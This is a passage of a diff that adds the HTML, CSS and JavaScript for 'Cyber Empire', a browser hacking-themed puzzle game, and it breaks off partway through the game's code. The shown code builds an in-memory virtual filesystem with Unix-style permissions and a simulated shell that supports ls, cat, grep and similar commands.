@@ -1,0 +1,3280 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
+<meta name="theme-color" content="#070a0f">
+<title>Cyber Empire</title>
+<script src="https://game-cdn.poki.com/scripts/v2/poki-sdk.js"></script>
+<meta name="description" content="A hacking puzzle game. Real Linux commands, thirty jobs, one client who is not telling you everything.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='12' fill='%230b1017'/%3E%3Cpath d='M16 22l12 10-12 10' stroke='%2338e1c8' stroke-width='5' fill='none' stroke-linecap='round' stroke-linejoin='round'/%3E%3Crect x='34' y='38' width='16' height='5' rx='2' fill='%23f2b544'/%3E%3C/svg%3E">
+<style>
+:root {
+  --bg: #06080b;
+  --panel: #0c1016;
+  --panel2: #111721;
+  --line: #1c2734;
+  --text: #cfdae4;
+  --dim: #6d8091;
+  --accent: #35e0c4;
+  --amber: #f0b64a;
+  --red: #ff5f6d;
+  --green: #57e389;
+  --mono: ui-monospace, "SF Mono", "JetBrains Mono", "Cascadia Mono", Menlo, Consolas, "Liberation Mono", monospace;
+}
+
+* { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+html, body {
+  margin: 0; padding: 0; height: 100%; overflow: hidden;
+  background: var(--bg); color: var(--text);
+  font-family: var(--mono); font-size: 15px;
+  -webkit-font-smoothing: antialiased;
+  overscroll-behavior: none;
+}
+body::before {
+  content: ""; position: fixed; inset: 0; pointer-events: none; z-index: 9;
+  background: radial-gradient(120% 90% at 50% 0%, rgba(53, 224, 196, 0.05), transparent 60%);
+}
+body::after {
+  content: ""; position: fixed; inset: 0; pointer-events: none; z-index: 10; opacity: 0.35;
+  background: repeating-linear-gradient(to bottom, rgba(255, 255, 255, 0.017) 0 1px, transparent 1px 3px);
+}
+#app { position: fixed; inset: 0; }
+.screen { position: absolute; inset: 0; display: flex; flex-direction: column; }
+.hidden { display: none !important; }
+
+/* ---------------- boot ---------------- */
+#screen-boot { justify-content: center; align-items: flex-start; padding: 8vh 7vw; }
+#boot-log { font-size: 13.5px; line-height: 1.7; color: var(--dim); white-space: pre-wrap; }
+#boot-log .ok { color: var(--accent); }
+#boot-log .hi { color: var(--text); }
+
+/* ---------------- menu ---------------- */
+#screen-menu { overflow-y: auto; padding: max(24px, env(safe-area-inset-top)) 22px 26px; }
+.menu-wrap { width: 100%; max-width: 860px; margin: auto; }
+.brand { display: flex; align-items: baseline; gap: 12px; flex-wrap: wrap; }
+.brand h1 {
+  margin: 0; font-size: clamp(30px, 7vw, 62px); letter-spacing: 0.12em; font-weight: 700;
+  color: #eaf3f8; text-shadow: 0 0 34px rgba(53, 224, 196, 0.22);
+}
+.brand h1 span { color: var(--accent); }
+.brand .tag { color: var(--dim); font-size: 12.5px; letter-spacing: 0.18em; }
+.menu-sub { color: var(--dim); font-size: 13px; margin: 14px 0 26px; line-height: 1.6; max-width: 52ch; }
+.menu-sub b { color: var(--amber); font-weight: 500; }
+.menu-actions { display: flex; gap: 12px; flex-wrap: wrap; margin-bottom: 26px; }
+.btn {
+  font-family: var(--mono); font-size: 14px; letter-spacing: 0.06em;
+  background: var(--panel2); color: var(--text); border: 1px solid var(--line);
+  padding: 12px 20px; border-radius: 8px; cursor: pointer; transition: border-color .15s, color .15s, background .15s, transform .08s;
+}
+.btn:hover { border-color: rgba(53, 224, 196, 0.55); color: #fff; }
+.btn:active { transform: translateY(1px); }
+.btn.primary { background: rgba(53, 224, 196, 0.12); border-color: rgba(53, 224, 196, 0.5); color: #eafff9; }
+.btn.ghost { background: transparent; }
+.btn:disabled { opacity: .4; cursor: default; }
+.menu-stats { display: flex; gap: 26px; flex-wrap: wrap; font-size: 12.5px; color: var(--dim); margin-bottom: 30px; }
+.menu-stats b { color: var(--text); font-weight: 500; }
+.jobs-head { font-size: 11.5px; letter-spacing: 0.22em; color: var(--dim); margin-bottom: 12px; }
+.jobs-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(96px, 1fr)); gap: 8px; }
+.job-cell {
+  border: 1px solid var(--line); background: var(--panel); border-radius: 7px; padding: 9px 10px;
+  font-size: 11.5px; color: var(--dim); cursor: pointer; text-align: left; min-height: 62px;
+  display: flex; flex-direction: column; gap: 4px; transition: border-color .15s, color .15s;
+}
+.job-cell .n { font-size: 10px; letter-spacing: 0.14em; }
+.job-cell .t { color: var(--text); font-size: 12px; line-height: 1.25; }
+.job-cell.done { border-color: rgba(87, 227, 137, 0.3); }
+.job-cell.done .n { color: var(--green); }
+.job-cell.locked { opacity: .38; cursor: not-allowed; }
+.job-cell:not(.locked):hover { border-color: rgba(53, 224, 196, 0.5); }
+.menu-foot { margin-top: 28px; font-size: 11.5px; color: #43525f; line-height: 1.7; }
+
+/* ---------------- game ---------------- */
+#screen-game { padding: env(safe-area-inset-top) 0 env(safe-area-inset-bottom); }
+#hud {
+  display: flex; align-items: center; justify-content: space-between; gap: 10px;
+  padding: 8px 12px; border-bottom: 1px solid var(--line); background: rgba(9, 13, 18, 0.92);
+  flex: 0 0 auto; min-height: 46px;
+}
+.hud-left, .hud-right { display: flex; align-items: center; gap: 8px; min-width: 0; }
+.hud-id { display: flex; flex-direction: column; min-width: 0; }
+.hud-job { font-size: 10px; letter-spacing: 0.2em; color: var(--accent); }
+.hud-title { font-size: 13px; color: var(--text); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.hud-credits { font-size: 11.5px; color: var(--amber); letter-spacing: 0.08em; }
+.icon-btn {
+  background: transparent; border: 1px solid var(--line); color: var(--dim);
+  width: 32px; height: 32px; border-radius: 7px; cursor: pointer; font-size: 14px; line-height: 1;
+  font-family: var(--mono); display: flex; align-items: center; justify-content: center;
+}
+.icon-btn:hover { color: var(--accent); border-color: rgba(53, 224, 196, 0.5); }
+.icon-btn.off { opacity: .45; }
+#objective {
+  display: flex; gap: 10px; align-items: baseline; padding: 8px 14px; font-size: 12.5px;
+  color: #a9bcc9; border-bottom: 1px solid var(--line); background: rgba(13, 18, 25, 0.7); flex: 0 0 auto;
+}
+#objective.done { color: var(--green); }
+.obj-label { font-size: 9.5px; letter-spacing: 0.22em; color: var(--dim); flex: 0 0 auto; }
+#objective-text { line-height: 1.4; }
+
+#terminal-wrap { flex: 1 1 auto; display: flex; flex-direction: column; min-height: 0; }
+#terminal {
+  flex: 1 1 auto; min-height: 0; display: flex; flex-direction: column; overflow: hidden;
+  font-size: clamp(12px, 1.55vw, 14.5px); line-height: 1.55; outline: none;
+}
+#scrollback { flex: 1 1 auto; min-height: 0; overflow-y: auto; overflow-x: hidden; padding: 14px 14px 6px; -webkit-overflow-scrolling: touch; }
+#scrollback .line { white-space: pre-wrap; word-break: break-word; margin: 0; }
+#scrollback .line.cmd { color: #e6f1f7; }
+#scrollback .line.sys { color: var(--amber); }
+#scrollback .line.gap { height: 0.7em; }
+.hl { background: rgba(240, 182, 74, 0.2); color: #ffd98a; border-radius: 2px; }
+.ac { color: var(--accent); }
+.dim { color: var(--dim); }
+.bad { color: var(--red); }
+
+#inputline { flex: 0 0 auto; display: flex; align-items: center; gap: 8px; padding: 2px 14px 14px; flex-wrap: wrap; }
+.prompt { color: var(--accent); white-space: nowrap; }
+#input-text { white-space: pre-wrap; word-break: break-all; }
+.cursor { color: var(--accent); animation: blink 1.05s steps(1) infinite; }
+.cursor.off { animation: none; opacity: 0; }
+@keyframes blink { 50% { opacity: 0; } }
+#hidden-input {
+  position: absolute; opacity: 0; width: 1px; height: 1px; border: 0; padding: 0;
+  left: 8px; bottom: 8px; font-size: 16px; color: transparent; background: transparent;
+}
+#keybar {
+  flex: 0 0 auto; display: flex; gap: 8px; padding: 8px 10px 10px; align-items: center;
+  border-top: 1px solid var(--line); background: rgba(9, 13, 18, 0.95);
+}
+.chips-scroll { display: flex; gap: 8px; overflow-x: auto; flex: 1 1 auto; scrollbar-width: none; }
+.chips-scroll::-webkit-scrollbar { display: none; }
+.chips-keys { display: flex; gap: 6px; flex: 0 0 auto; }
+@media (max-width: 720px) {
+  #scrollback { padding: 12px 11px 4px; }
+  #inputline { padding: 2px 11px 12px; }
+}
+.chip {
+  flex: 0 0 auto; font-family: var(--mono); font-size: 12px; color: #b9cbd7;
+  background: var(--panel2); border: 1px solid var(--line); border-radius: 16px;
+  padding: 7px 12px; cursor: pointer; white-space: nowrap;
+}
+.chip:active { background: rgba(53, 224, 196, 0.16); color: #fff; }
+.chip.key { color: var(--accent); border-color: rgba(53, 224, 196, 0.35); min-width: 42px; text-align: center; }
+.chip.run { color: #04120f; background: var(--accent); border-color: var(--accent); font-weight: 600; }
+
+/* ---------------- overlays ---------------- */
+.overlay {
+  position: absolute; inset: 0; z-index: 20; display: flex; align-items: center; justify-content: center;
+  padding: 20px; background: rgba(3, 5, 8, 0.78); backdrop-filter: blur(3px);
+}
+.card {
+  width: 100%; max-width: 580px; max-height: 86vh; overflow-y: auto;
+  background: var(--panel); border: 1px solid var(--line); border-radius: 12px;
+  padding: 22px 22px 18px; box-shadow: 0 24px 80px rgba(0, 0, 0, 0.6);
+  animation: rise .18s ease-out;
+}
+@keyframes rise { from { opacity: 0; transform: translateY(10px); } }
+.card .from {
+  font-size: 10.5px; letter-spacing: 0.22em; color: var(--amber); margin-bottom: 12px;
+  display: flex; justify-content: space-between; align-items: center;
+}
+.card .from .sig { color: var(--dim); letter-spacing: 0.1em; }
+.card .body { font-size: 13.5px; line-height: 1.65; color: #c9d7e1; white-space: pre-wrap; }
+.card .body b { color: var(--amber); font-weight: 500; }
+.card .goal-line { margin-top: 14px; padding-top: 12px; border-top: 1px solid var(--line); font-size: 12.5px; color: var(--dim); }
+.card .goal-line b { color: var(--accent); font-weight: 500; }
+.card .actions { display: flex; gap: 10px; margin-top: 18px; flex-wrap: wrap; }
+.card h2 { margin: 0 0 6px; font-size: 17px; letter-spacing: 0.1em; color: #eaf3f8; }
+.card .sub { color: var(--dim); font-size: 12px; margin-bottom: 14px; letter-spacing: 0.06em; }
+.pay { color: var(--green); font-size: 13px; margin: 12px 0 0; }
+.choice-opt {
+  display: block; width: 100%; text-align: left; margin-bottom: 10px; padding: 14px 16px;
+  background: var(--panel2); border: 1px solid var(--line); border-radius: 9px; color: var(--text);
+  font-family: var(--mono); font-size: 13.5px; cursor: pointer; line-height: 1.5;
+}
+.choice-opt:hover { border-color: rgba(53, 224, 196, 0.55); }
+.choice-opt .note { display: block; color: var(--dim); font-size: 11.5px; margin-top: 6px; }
+.hint-line { color: var(--amber); }
+.end-title { font-size: 19px; letter-spacing: 0.12em; color: var(--accent); margin: 0 0 14px; line-height: 1.4; }
+.end-body { font-size: 13.5px; line-height: 1.7; color: #c9d7e1; white-space: pre-wrap; }
+
+@media (max-width: 720px) {
+  #terminal { font-size: 12.5px; }
+  .hud-title { font-size: 12px; }
+  #objective { font-size: 11.5px; padding: 7px 11px; }
+  .card { padding: 18px 16px 16px; border-radius: 10px; }
+  .card .body { font-size: 13px; }
+  .brand h1 { letter-spacing: 0.08em; }
+}
+@media (max-height: 460px) {
+  #objective { display: none; }
+}
+
+</style>
+</head>
+<body>
+<div id="app">
+  <div id="screen-boot" class="screen"><div id="boot-log"></div></div>
+  <div id="screen-menu" class="screen hidden"></div>
+  <div id="screen-game" class="screen hidden">
+    <header id="hud">
+      <div class="hud-left">
+        <button id="btn-menu" class="icon-btn" aria-label="Menu" title="Menu">&#9776;</button>
+        <div class="hud-id">
+          <span id="hud-job" class="hud-job">JOB</span>
+          <span id="hud-title" class="hud-title"></span>
+        </div>
+      </div>
+      <div class="hud-right">
+        <span id="hud-credits" class="hud-credits">0 CR</span>
+        <button id="btn-brief" class="icon-btn" aria-label="Brief" title="Client brief">&#9993;</button>
+        <button id="btn-hint" class="icon-btn" aria-label="Hint" title="Hint">?</button>
+        <button id="btn-sound" class="icon-btn" aria-label="Sound" title="Sound">&#9834;</button>
+      </div>
+    </header>
+    <div id="objective"><span class="obj-label">OBJECTIVE</span><span id="objective-text"></span></div>
+    <div id="terminal-wrap">
+      <div id="terminal" tabindex="0">
+        <div id="scrollback" aria-live="polite"></div>
+        <div id="inputline">
+          <span id="prompt" class="prompt">zero@relay:~$</span>
+          <span id="input-text"></span><span id="cursor" class="cursor">&#9608;</span>
+          <input id="hidden-input" type="text" autocomplete="off" autocorrect="off" autocapitalize="off" spellcheck="false" aria-label="Terminal input">
+        </div>
+      </div>
+      <div id="keybar"></div>
+    </div>
+  </div>
+  <div id="overlay" class="overlay hidden"></div>
+</div>
+<script>
+/* ===== js/vfs.js ===== */
+/* Cyber Empire - virtual filesystem.
+   A real model: nodes with type, mode, owner, group, content, symlinks.
+   Every shell command goes through it, and levels are judged on its state. */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var V = (CE.VFS = {});
+
+  /* ---------- node constructors ---------- */
+  V.dir = function (mode, owner) {
+    return { t: 'd', mode: mode === undefined ? 493 : mode, owner: owner || 'root:root', kids: {}, mtime: Date.now() };
+  };
+  V.file = function (text, mode, owner) {
+    return { t: 'f', c: text || '', mode: mode === undefined ? 420 : mode, owner: owner || 'root:root', mtime: Date.now(), lock: null };
+  };
+  V.link = function (to, owner) {
+    return { t: 'l', to: to, mode: 511, owner: owner || 'root:root', mtime: Date.now() };
+  };
+
+  /* ---------- paths ---------- */
+  V.normalize = function (p) {
+    var abs = p.charAt(0) === '/';
+    var out = [];
+    p.split('/').forEach(function (seg) {
+      if (!seg || seg === '.') return;
+      if (seg === '..') { if (out.length) out.pop(); return; }
+      out.push(seg);
+    });
+    return (abs ? '/' : '') + out.join('/') || (abs ? '/' : '.');
+  };
+  V.join = function (cwd, p) {
+    if (!p) return cwd;
+    if (p.charAt(0) === '/') return V.normalize(p);
+    return V.normalize(cwd === '/' ? '/' + p : cwd + '/' + p);
+  };
+  V.dirname = function (p) {
+    if (p === '/') return '/';
+    var i = p.lastIndexOf('/');
+    return i <= 0 ? '/' : p.slice(0, i);
+  };
+  V.basename = function (p) {
+    if (p === '/') return '/';
+    return p.slice(p.lastIndexOf('/') + 1);
+  };
+
+  /* ---------- lookup ---------- */
+  /* Returns the node at path, following symlinks unless follow === false.
+     A dangling link resolves to null. */
+  V.get = function (root, path, follow) {
+    if (follow === undefined) follow = true;
+    var cur = root;
+    var parts = V.normalize(path).split('/').filter(Boolean);
+    var seen = 0;
+    for (var i = 0; i < parts.length; i++) {
+      if (!cur || cur.t !== 'd') return null;
+      var next = cur.kids[parts[i]];
+      if (!next) return null;
+      if (next.t === 'l' && (follow || i < parts.length - 1)) {
+        if (++seen > 12) return null;
+        var base = V.normalize(V.dirname('/' + parts.slice(0, i + 1).join('/')));
+        var target = next.to.charAt(0) === '/' ? next.to : base + '/' + next.to;
+        var rest = parts.slice(i + 1).join('/');
+        return V.get(root, V.normalize(target + (rest ? '/' + rest : '')), follow);
+      }
+      cur = next;
+    }
+    return cur;
+  };
+  V.getRaw = function (root, path) { return V.get(root, path, false); };
+
+  /* ---------- permissions ---------- */
+  V.ownerName = function (node) { return String(node.owner || 'root:root').split(':')[0]; };
+  V.groupName = function (node) { var p = String(node.owner || 'root:root').split(':'); return p[1] || p[0]; };
+
+  V.bits = function (node, who) {
+    var m = node.mode;
+    if (who === 'u') return (m >> 6) & 7;
+    if (who === 'g') return (m >> 3) & 7;
+    return m & 7;
+  };
+
+  /* user: {name, uid, gid, groups:[names]} */
+  V.who = function (node, user) {
+    if (user.uid === 0) return 'u';
+    if (user.name === V.ownerName(node)) return 'u';
+    var g = V.groupName(node);
+    if (user.name === g || (user.groups && user.groups.indexOf(g) >= 0)) return 'g';
+    return 'o';
+  };
+  V.can = function (node, user, what) {
+    if (!node) return false;
+    if (user.uid === 0) return true; // root
+    var bit = what === 'r' ? 4 : what === 'w' ? 2 : 1;
+    return (V.bits(node, V.who(node, user)) & bit) === bit;
+  };
+
+  V.modeString = function (node) {
+    var s = node.t === 'd' ? 'd' : node.t === 'l' ? 'l' : '-';
+    var m = node.mode;
+    var tri = function (v) {
+      return (v & 4 ? 'r' : '-') + (v & 2 ? 'w' : '-') + (v & 1 ? 'x' : '-');
+    };
+    return s + tri((m >> 6) & 7) + tri((m >> 3) & 7) + tri(m & 7);
+  };
+  V.size = function (node) {
+    if (node.t === 'd') return 4096;
+    if (node.t === 'l') return String(node.to).length;
+    return (node.c || '').length;
+  };
+
+  /* ---------- tree building from a level spec ---------- */
+  /* spec: { '/abs/path': node }  - missing parents are created 755 root. */
+  V.build = function (spec) {
+    var root = V.dir(493, 'root:root');
+    Object.keys(spec || {}).forEach(function (p) {
+      var node = spec[p];
+      var parts = V.normalize(p).split('/').filter(Boolean);
+      if (!parts.length) return;
+      var cur = root;
+      for (var i = 0; i < parts.length; i++) {
+        var last = i === parts.length - 1;
+        if (last) {
+          var existing = cur.kids[parts[i]];
+          if (node.t === 'd' && existing && existing.t === 'd') {
+            // keep children, take the new mode/owner
+            node.kids = Object.assign({}, existing.kids, node.kids);
+          }
+          cur.kids[parts[i]] = node;
+        } else {
+          if (!cur.kids[parts[i]]) cur.kids[parts[i]] = V.dir(493, 'root:root');
+          else if (cur.kids[parts[i]].t !== 'd') {
+            // path goes through a file: replace with a dir so the level still builds
+            cur.kids[parts[i]] = V.dir(493, 'root:root');
+          }
+          cur = cur.kids[parts[i]];
+        }
+      }
+    });
+    return root;
+  };
+
+  /* ---------- mutation helpers ---------- */
+  V.mkdir = function (root, path, mode, owner) {
+    var parent = V.get(root, V.dirname(path));
+    if (!parent || parent.t !== 'd') return false;
+    if (parent.kids[V.basename(path)]) return false;
+    parent.kids[V.basename(path)] = V.dir(mode, owner);
+    return true;
+  };
+  V.write = function (root, path, text, append) {
+    var node = V.get(root, path);
+    if (node && node.t === 'f') {
+      node.c = append ? node.c + text : text;
+      node.mtime = Date.now();
+      return true;
+    }
+    var parent = V.get(root, V.dirname(path));
+    if (!parent || parent.t !== 'd') return false;
+    parent.kids[V.basename(path)] = V.file(text, 420, parent.owner);
+    return true;
+  };
+  V.remove = function (root, path, recursive) {
+    var parent = V.get(root, V.dirname(path));
+    if (!parent || parent.t !== 'd') return false;
+    var name = V.basename(path);
+    var node = parent.kids[name];
+    if (!node) return false;
+    if (node.t === 'd' && Object.keys(node.kids).length && !recursive) return false;
+    delete parent.kids[name];
+    return true;
+  };
+
+  /* ---------- flat listing for `find` / `ls -R` ---------- */
+  V.walk = function (root, start, out, depth) {
+    out = out || [];
+    depth = depth === undefined ? 0 : depth;
+    var node = V.get(root, start, false);
+    if (!node) return out;
+    out.push({ path: V.normalize(start), node: node, depth: depth });
+    if (node.t === 'd' && depth < 12) {
+      Object.keys(node.kids).forEach(function (k) {
+        var child = start === '/' ? '/' + k : start + '/' + k;
+        V.walk(root, child, out, depth + 1);
+      });
+    }
+    return out;
+  };
+
+  V.clone = function (node) { return JSON.parse(JSON.stringify(node)); };
+})();
+
+/* ===== js/shell.js ===== */
+/* Cyber Empire - the shell.
+   Parses a line, runs real commands against the virtual filesystem, returns output.
+   Markup inside output lines: \x01..\x02 highlight, \x03..\x04 accent,
+   \x05..\x06 dim, \x07..\x08 bad. The terminal renders them. */
+(function () {
+  var CE = (window.CE = window.CE || {});
+  var V = CE.VFS;
+  var S = (CE.Shell = {});
+  var HL = function (s) { return '\x01' + s + '\x02'; };
+  var AC = function (s) { return '\x03' + s + '\x04'; };
+  var DM = function (s) { return '\x05' + s + '\x06'; };
+  var BAD = function (s) { return '\x07' + s + '\x08'; };
+  S.HL = HL; S.AC = AC; S.DM = DM; S.BAD = BAD;
+
+  /* ---------------- tokenizer ---------------- */
+  S.splitPipeline = function (line) {
+    var segs = [], cur = '', q = null;
+    for (var i = 0; i < line.length; i++) {
+      var ch = line[i];
+      if (q) { cur += ch; if (ch === q) q = null; continue; }
+      if (ch === '"' || ch === "'") { q = ch; cur += ch; continue; }
+      if (ch === '|') { segs.push(cur); cur = ''; continue; }
+      cur += ch;
+    }
+    segs.push(cur);
+    return segs;
+  };
+
+  S.tokenize = function (seg) {
+    var out = [], cur = '', q = null, esc = false;
+    for (var i = 0; i < seg.length; i++) {
+      var ch = seg[i];
+      if (esc) { cur += ch; esc = false; continue; }
+      if (ch === '\\') { esc = true; continue; }
+      if (q) { if (ch === q) q = null; else cur += ch; continue; }
+      if (ch === '"' || ch === "'") { q = ch; continue; }
+      if (ch === ' ' || ch === '\t') { if (cur !== '') { out.push(cur); cur = ''; } continue; }
+      cur += ch;
+    }
+    if (cur !== '') out.push(cur);
+    return out;
+  };
+
+  /* ---------------- helpers ---------------- */
+  function abs(ctx, p) {
+    if (!p) return ctx.cwd;
+    if (p === '~') return ctx.home || '/home/' + ctx.user.name;
+    if (p.indexOf('~/') === 0) return V.normalize((ctx.home || '/home/' + ctx.user.name) + p.slice(1));
+    return V.join(ctx.cwd, p);
+  }
+  S.abs = abs;
+
+  function ok(out) { return { out: out || [], err: [], code: 0 }; }
+  function bad(msg, code) { return { out: [], err: Array.isArray(msg) ? msg : [msg], code: code === undefined ? 1 : code }; }
+
+  function need(node, ctx, what, label) {
+    if (!V.can(node, ctx.user, what)) {
+      return BAD(label + ': Permission denied');
+    }
+    return null;
+  }
+
+  function readFile(ctx, path) {
+    var node = V.get(ctx.fs, path);
+    if (!node) return { err: 'No such file or directory' };
+    if (node.t === 'd') return { err: 'Is a directory' };
+    var denied = need(node, ctx, 'r', V.basename(path));
+    if (denied) return { err: null, denied: denied };
+    return { text: node.c };
+  }
+
+  function lineCount(t) { return t === '' ? 0 : t.split('\n').length - (/\n$/.test(t) ? 1 : 0); }
+  function lines(t) {
+    if (t === '') return [];
+    var a = t.split('\n');
+    if (a.length && a[a.length - 1] === '') a.pop();
+    return a;
+  }
+  S.lines = lines;
+
+  function fmtDate(ts) {
+    var d = new Date(ts || Date.now());
+    var mon = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'][d.getMonth()];
+    var p = function (n) { return (n < 10 ? '0' : '') + n; };
+    return mon + ' ' + (d.getDate() < 10 ? ' ' + d.getDate() : d.getDate()) + ' ' + p(d.getHours()) + ':' + p(d.getMinutes());
+  }
+
+  function parseFlags(argv, withValue) {
+    var flags = {}, rest = [];
+    withValue = withValue || [];
+    for (var i = 0; i < argv.length; i++) {
+      var a = argv[i];
+      if (a.length > 1 && a.charAt(0) === '-' && a !== '--' && !/^-\d+$/.test(a)) {
+        if (a.slice(0, 2) === '--') { flags[a.slice(2)] = true; continue; }
+        var letters = a.slice(1);
+        var consumed = false;
+        for (var j = 0; j < letters.length; j++) {
+          var L = letters[j];
+          if (withValue.indexOf(L) >= 0 && j === letters.length - 1) {
+            flags[L] = argv[++i]; consumed = true;
+          } else if (withValue.indexOf(L) >= 0) {
+            flags[L] = letters.slice(j + 1); consumed = true; break;
+          } else flags[L] = true;
+        }
+        if (consumed) continue;
+        continue;
+      }
+      rest.push(a);
+    }
+    return { f: flags, a: rest };
+  }
+
+  /* ---------------- command table ---------------- */
+  var C = {};
+
+  C.pwd = function (ctx) { return ok([ctx.cwd]); };
+
+  C.cd = function (ctx, argv) {
+    var target = argv[0] ? abs(ctx, argv[0]) : (ctx.home || '/home/' + ctx.user.name);
+    var node = V.get(ctx.fs, target);
+    if (!node) return bad('cd: ' + (argv[0] || target) + ': No such file or directory');
+    if (node.t !== 'd') return bad('cd: ' + argv[0] + ': Not a directory');
+    var denied = need(node, ctx, 'x', 'cd');
+    if (denied) return bad('cd: ' + argv[0] + ': Permission denied');
+    ctx.cwd = target;
+    return ok();
+  };
+
+  C.ls = function (ctx, argv) {
+    var p = parseFlags(argv, ['w']);
+    var f = p.f;
+    var targets = p.a.length ? p.a : ['.'];
+    var out = [];
+    targets.forEach(function (t, ti) {
+      var path = abs(ctx, t);
+      var node = V.getRaw(ctx.fs, path);
+      if (!node) { out.push(BAD('ls: cannot access ' + t + ': No such file or directory')); return; }
+      if (node.t !== 'd') { out.push(lsLine(ctx, node, V.basename(path), f)); return; }
+      var denied = need(node, ctx, 'r', 'ls');
+      if (denied) { out.push(denied); return; }
+      if (targets.length > 1) out.push(V.normalize(path) + ':');
+      var names = Object.keys(node.kids).sort();
+      if (!f.a) names = names.filter(function (n) { return n.charAt(0) !== '.'; });
+      if (f.l) {
+        out.push(DM('total ' + names.length));
+        names.forEach(function (n) { out.push(lsLine(ctx, node.kids[n], n, f)); });
+      } else if (names.length) {
+        out.push(names.map(function (n) {
+          var k = node.kids[n];
+          return k.t === 'd' ? AC(n + '/') : n;
+        }).join('  '));
+      }
+      if (f.R) {
+        names.forEach(function (n) {
+          var k = node.kids[n];
+          if (k.t !== 'd') return;
+          out.push('');
+          out.push(V.normalize(path + '/' + n) + ':');
+          var sub = C.ls.call(C, Object.assign({}, ctx, { cwd: V.normalize(path + '/' + n) }), f.l ? ['-l'] : []);
+          sub.out.forEach(function (l) { out.push(l); });
+        });
+      }
+    });
+    return ok(out);
+  };
+
+  function lsLine(ctx, node, name, f) {
+    if (!f.l) return node.t === 'd' ? AC(name) : name;
+    var mode = V.modeString(node);
+    var modeC = mode.charAt(0) === 'd' ? AC(mode) : mode;
+    var owner = V.ownerName(node), group = V.groupName(node);
+    var size = String(V.size(node));
+    var line = modeC + ' 1 ' + owner + ' ' + group + ' ' +
+      '     '.slice(0, Math.max(0, 6 - size.length)) + size + ' ' +
+      fmtDate(node.mtime) + ' ' + (node.t === 'd' ? AC(name) : name);
+    if (node.t === 'l') line += DM(' -> ' + node.to);
+    return line;
+  }
+
+  C.cat = function (ctx, argv, stdin) {
+    var p = parseFlags(argv);
+    var files = p.a;
+    var out = [];
+    if (!files.length) return ok(stdin === undefined ? [] : lines(stdin));
+    files.forEach(function (f) {
+      var path = abs(ctx, f);
+      var node = V.get(ctx.fs, path);
+      if (!node) { out.push(BAD('cat: ' + f + ': No such file or directory')); return; }
+      if (node.t === 'd') { out.push(BAD('cat: ' + f + ': Is a directory')); return; }
+      var denied = need(node, ctx, 'r', 'cat');
+      if (denied) { out.push(denied); return; }
+      ctx.markRead(path, node.c);
+      var ls = lines(node.c);
+      if (p.f.n) {
+        var w = String(ls.length).length;
+        ls = lines(node.c).map(function (l, i) {
+          var n = String(i + 1);
+          while (n.length < w) n = ' ' + n;
+          return DM(n) + '  ' + l;
+        });
+      }
+      ls.forEach(function (l) { out.push(l); });
+    });
+    return ok(out);
+  };
+
+  C.head = function (ctx, argv, stdin) { return S.headTail(ctx, argv, stdin, 'head'); };
+  C.tail = function (ctx, argv, stdin) { return S.headTail(ctx, argv, stdin, 'tail'); };
+
+  S.headTail = function (ctx, argv, stdin, which) {
+    var p = parseFlags(argv, ['n']);
+    var inline = p.a.length && /^-(\d+)$/.test(p.a[0]) ? p.a.shift().slice(1) : null;
+    var n = parseInt(p.f.n || inline || '10', 10);
+    if (isNaN(n)) n = 10;
+    var src;
+    if (p.a.length) {
+      var r = readFile(ctx, abs(ctx, p.a[0]));
+      if (r.err) return bad(which + ': ' + p.a[0] + ': ' + r.err);
+      if (r.denied) return bad(r.denied);
+      ctx.markRead(abs(ctx, p.a[0]), r.text);
+      src = lines(r.text);
+    } else src = lines(stdin || '');
+    return ok(which === 'head' ? src.slice(0, n) : src.slice(Math.max(0, src.length - n)));
+  };
+
+  function regexFrom(pat, icase) {
+    var src = pat;
+    try { new RegExp(src); } catch (e) { src = pat.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'); }
+    try { return new RegExp(src, icase ? 'i' : ''); } catch (e) { return new RegExp(pat.replace(/[.*+?^${}()|[\]\\]/g, '\\$&'), icase ? 'i' : ''); }
+  }
+  S.regexFrom = regexFrom;
+
+  C.grep = function (ctx, argv, stdin) {
+    var p = parseFlags(argv, ['e', 'm']);
+    var f = p.f;
+    if (!p.a.length) return bad('Usage: grep [-rinv] pattern [file...]');
+    var pat = p.a.shift();
+    var re = regexFrom(pat, f.i);
+    var out = [], matches = 0;
+    function scan(text, label, path) {
+      var ls = lines(text);
+      var hits = 0;
+      ls.forEach(function (l, i) {
+        var hit = re.test(l);
+        if (f.v) hit = !hit;
+        if (!hit) return;
+        hits++;
+        if (f.l) return;
+        if (f.c) return;
+        var shown = l;
+        if (!f.v) {
+          try { shown = l.replace(new RegExp(re.source, re.flags + 'g'), function (m) { return HL(m); }); } catch (e) {}
+        }
+        out.push((f.n ? DM(String(i + 1) + ':') : '') + (label ? AC(label + ':') : '') + shown);
+      });
+      if (f.c) out.push(String(hits));
+      if (f.l && hits) out.push(label || path);
+      matches += hits;
+    }
+    if (f.r) {
+      var roots = p.a.length ? p.a : ['.'];
+      roots.forEach(function (r) {
+        var start = abs(ctx, r);
+        V.walk(ctx.fs, start).forEach(function (it) {
+          if (it.node.t !== 'f') return;
+          if (!V.can(it.node, ctx.user, 'r')) return;
+          ctx.markRead(it.path, it.node.c);
+          scan(it.node.c, it.path.replace(/^\.\//, ''), it.path);
+        });
+      });
+    } else if (p.a.length) {
+      p.a.forEach(function (file) {
+        var path = abs(ctx, file);
+        var r = readFile(ctx, path);
+        if (r.err) { out.push(BAD('grep: ' + file + ': ' + r.err)); return; }
+        if (r.denied) { out.push(r.denied); return; }
+        ctx.markRead(path, r.text);
+        scan(r.text, p.a.length > 1 ? file : '', path);
+      });
+    } else {
+      scan(stdin || '', '', 'stdin');
+    }
+    return { out: out, err: [], code: matches ? 0 : 1 };
+  };
+
+  C.find = function (ctx, argv) {
+    var start = '.', name = null, type = null, maxdepth = 99;
+    var i = 0;
+    if (argv[0] && argv[0].charAt(0) !== '-') { start = argv[0]; i = 1; }
+    for (; i < argv.length; i++) {
